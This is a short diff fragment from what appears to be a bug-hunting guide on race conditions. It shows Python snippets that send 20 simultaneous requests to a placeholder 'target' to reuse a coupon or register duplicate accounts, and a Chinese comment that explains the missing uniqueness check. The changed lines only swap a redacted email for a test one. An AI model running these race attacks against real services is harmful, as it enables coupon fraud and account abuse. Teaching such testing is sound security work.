@@ -94,7 +94,7 @@ threads = [threading.Thread(target=use_coupon) for _ in range(20)]
 ```python
 def register():
     requests.post("https://target/api/register",
-                  json={"email":"<EMAIL-REDACTED>","username":"raceX","password":"x"})
+                  json={"email":"hunter+race@test.com","username":"raceX","password":"x"})
 
 threads = [threading.Thread(target=register) for _ in range(20)]
 # 如果 schema 没有 unique 约束 + check-then-create，可能创建多账号
